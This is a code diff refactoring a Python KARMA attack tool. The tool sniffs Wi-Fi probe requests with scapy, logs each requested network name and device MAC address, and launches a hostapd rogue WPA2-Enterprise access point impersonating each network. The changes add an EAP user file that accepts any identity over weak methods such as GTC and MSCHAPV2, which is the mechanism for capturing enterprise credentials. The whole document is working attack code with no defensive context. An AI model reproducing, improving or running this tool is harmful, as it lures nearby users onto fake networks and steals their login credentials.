@@ -1,22 +1,21 @@
-from scapy.all import Dot11, Dot11Elt, Dot11ProbeReq, sniff
+from scapy.all import sniff, Dot11ProbeReq, Dot11Elt
 import subprocess
 import os
 
 captured_ssids = set()
-_active_iface = "wlan0"
 
-def karma_handler(pkt):
+def karma_handler(pkt, iface):
     if pkt.haslayer(Dot11ProbeReq):
         try:
-            ssid = pkt[Dot11Elt].info.decode("utf-8", errors="ignore").strip()
+            ssid_layer = pkt.getlayer(Dot11Elt)
+            if ssid_layer.ID == 0:  # 0 is the SSID ID in 802.11 fields
+                ssid = ssid_layer.info.decode("utf-8", errors="ignore").strip()
+                if ssid and ssid not in captured_ssids:
+                    captured_ssids.add(ssid)
+                    print(f"[KARMA] Probe → SSID: '{ssid}' | MAC: {pkt.addr2}")
+                    spawn_ap_for_ssid(ssid, iface)
         except Exception:
-            return
-
-        if ssid and ssid not in captured_ssids:
-            captured_ssids.add(ssid)
-            print(f"[KARMA] Probe → SSID: '{ssid}' | MAC: {pkt.addr2}")
-            spawn_ap_for_ssid(ssid, _active_iface)
-
+            pass
 
 def spawn_ap_for_ssid(ssid, iface):
     base_dir = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
@@ -34,32 +33,38 @@ rsn_pairwise=CCMP
 ieee8021x=1
 eap_server=1
 eap_user_file=/tmp/eapx.eap_user
-ca_cert={cert_dir}/ca.pem
-server_cert={cert_dir}/server.pem
-private_key={cert_dir}/server.key
+ca_cert={os.path.join(cert_dir, 'ca.pem')}
+server_cert={os.path.join(cert_dir, 'server.pem')}
+private_key={os.path.join(cert_dir, 'server.key')}
+logger_stdout=-1
+logger_stdout_level=0
 """
-    safe = ssid.replace(" ", "_").replace("/", "").replace("\\", "")
-    path = f"/tmp/karma_{safe}.conf"
+    safe_ssid = ssid.replace(" ", "_").replace("/", "").replace("\\", "")
+    conf_path = f"/tmp/karma_{safe_ssid}.conf"
 
-    with open(path, "w") as f:
+    # Make sure eap user fallback exists
+    if not os.path.exists("/tmp/eapx.eap_user"):
+        with open("/tmp/eapx.eap_user", "w") as f:
+            f.write('*       PEAP,TTLS,TLS,FAST\n"t"*    GTC,MSCHAPV2,MD5,TTLS-PAP    [2]\n')
+
+    with open(conf_path, "w") as f:
         f.write(conf)
 
     subprocess.Popen(
-        ["hostapd", path],
+        ["hostapd", conf_path],
         stdout=subprocess.DEVNULL,
         stderr=subprocess.DEVNULL
     )
-    print(f"[KARMA] AP spawned for '{ssid}'")
-
+    print(f"[KARMA] AP daemon spawned for '{ssid}'")
 
 def start_karma(iface):
-    global _active_iface
-    _active_iface = iface
-    print(f"[*] KARMA active on {iface} — listening for all probe requests...")
-    print("[*] Press Ctrl+C to stop\n")
-    sniff(
-        iface=iface,
-        prn=karma_handler,
-        store=0,
-        filter="type mgt subtype probe-req"
-    )
+    print(f"\n[*] KARMA active on {iface} — listening for all probe requests...")
+    print("[*] Spawning fake WPA2-Enterprise APs dynamically. Press Ctrl+C to stop.\n")
+    try:
+        sniff(
+            iface=iface,
+            prn=lambda pkt: karma_handler(pkt, iface),
+            store=0
+        )
+    except KeyboardInterrupt:
+        print("\n[*] KARMA stopped by user.")
